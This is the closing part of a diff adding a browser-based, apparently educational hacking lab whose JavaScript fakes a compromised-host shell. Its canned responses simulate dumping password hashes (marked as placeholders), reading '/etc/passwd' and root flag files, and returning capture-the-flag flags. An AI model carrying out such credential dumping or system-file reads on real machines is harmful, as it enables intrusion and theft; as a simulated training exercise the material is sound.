+  case "hashdump":if(!win){out("[-] Not supported on this platform");break}hit("hash");out("Administrator:500:aad3b435b51404eeaad3b435b51404ee:SIMULATED0000000000000000000000a1:::\nGuest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::\nsvc_backup:1001:aad3b435b51404eeaad3b435b51404ee:SIMULATED0000000000000000000000b2:::\n<span class='m'>(Simulated hashes – in a real test these are sensitive evidence; handle per rules of engagement.)</span>");break;
+  case "ipconfig":out("IPv4 Address : "+s.ip+"\nNetmask      : 255.255.255.0");break;
+  case "pwd":out(win?"C:\\Windows\\system32":"/opt/tomcat");break;
+  case "ls":out(win?"Mode   Size  Name\n----   ----  ----\n40777  0     config\n100666 512   drivers.txt":"bin  conf  flag.txt  logs  webapps");break;
+  case "cat":if(!win&&/flag/.test(raw)){hit("flag3");out("<span class='g'>FLAG{default_creds_are_a_finding}</span>")}else out("[-] File not found");break;
+  default:out("[-] Unknown command: "+esc(c))}}
+ else{switch(c){case "id":hit("id");out("uid=0(root) gid=0(root)");break;case "whoami":out("root");break;case "hostname":out("legacy-ftp");break;
+  case "uname":out("Linux legacy-ftp 2.6.24-16-server i686 GNU/Linux");break;case "ls":out(raw.includes("/root")?"flag.txt":"bin boot etc home root tmp usr var");break;
+  case "cat":if(raw.includes("/root/flag.txt")){hit("flag1");out("<span class='g'>FLAG{supply_chain_backdoors_are_real}</span>")}else if(raw.includes("/etc/passwd"))out("root:x:0:0:root:/root:/bin/bash\nftp:x:107:65534::/home/ftp:/bin/false");else out("cat: No such file or directory");break;
+  default:out("sh: "+esc(c)+": command not found")}}}
+
+// input
+C.addEventListener("keydown",e=>{if(e.key==="Enter"){run(C.value);C.value=""}
+ else if(e.key==="ArrowUp"){S.hi=Math.max(0,S.hi-1);C.value=S.hist[S.hi]||"";e.preventDefault()}
+ else if(e.key==="ArrowDown"){S.hi=Math.min(S.hist.length,S.hi+1);C.value=S.hist[S.hi]||""}
+ else if(e.key==="Tab"){e.preventDefault();const p=C.value.split(" ");const l=p.pop();if(p[0]==="use"){const m=Object.keys(MODS).filter(x=>x.startsWith(l));if(m.length===1)C.value=p.concat(m[0]).join(" ");else if(m.length)out(m.join("  "))}}});
+document.querySelector("main").addEventListener("click",()=>C.focus());
+renderLabs();renderPanel();banner();setPrompt();
+</script></body></html>
